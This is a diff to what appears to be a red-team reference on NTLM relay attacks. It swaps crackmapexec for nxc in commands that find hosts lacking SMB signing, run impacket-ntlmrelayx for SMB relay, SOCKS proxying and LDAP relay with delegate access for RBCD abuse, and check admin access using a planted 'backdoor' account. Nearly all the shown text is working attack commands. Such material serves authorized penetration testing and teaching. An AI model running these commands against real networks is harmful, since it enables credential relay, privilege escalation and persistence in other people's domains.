@@ -6,7 +6,7 @@
 
 ```bash
 # 1. Find hosts without SMB signing (relay targets)
-crackmapexec smb <subnet>/24 --gen-relay-list relay_targets.txt
+nxc smb <subnet>/24 --gen-relay-list relay_targets.txt
 nmap --script smb2-security-mode -p 445 <subnet>/24 | grep -B5 "signing: disabled"
 
 # 2. Confirm NTLM is accepted (not blocked by EPA/channel binding)
@@ -40,7 +40,7 @@ impacket-ntlmrelayx -tf relay_targets.txt -smb2support -i
 
 # SOCKS proxy through relayed session
 impacket-ntlmrelayx -tf relay_targets.txt -smb2support -socks
-# Use: proxychains crackmapexec smb <target> -u '' -p ''
+# Use: proxychains nxc smb <target> -u '' -p ''
 
 # Relay to LDAP (create computer account, RBCD abuse)
 impacket-ntlmrelayx -t ldap://<dc_ip> --no-smb-server --no-wcf-server -smb2support --delegate-access
@@ -127,7 +127,7 @@ Priority: ADCS relay (ESC8) > LDAP relay > SMB relay.
 
 ```bash
 # SMB relay success → verify local admin
-crackmapexec smb <relay_target> -u backdoor -p 'P@ss123!'
+nxc smb <relay_target> -u backdoor -p 'P@ss123!'
 
 # LDAP relay → created computer account EVIL$
 # Use for RBCD: see references/kerberos-attacks.md §RBCD
